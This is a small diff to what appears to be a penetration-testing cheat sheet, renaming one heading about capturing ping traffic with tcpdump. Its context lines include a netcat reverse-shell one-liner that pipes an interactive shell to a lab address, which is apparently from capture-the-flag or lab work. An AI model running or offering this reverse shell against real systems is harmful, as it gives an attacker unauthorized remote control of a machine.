@@ -105,7 +105,7 @@ echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.2 1234 >/tm
 netstat -tunleep4 | grep -v "127.0.0" | awk '{print $6}' | grep LISTEN | wc -l
 ```
 
-### Get ping
+### Capture ping
 `sudo tcpdump -i tun0 icmp`
 https://www.ibm.com/support/pages/using-tcpdump-verify-icmp-polling
 
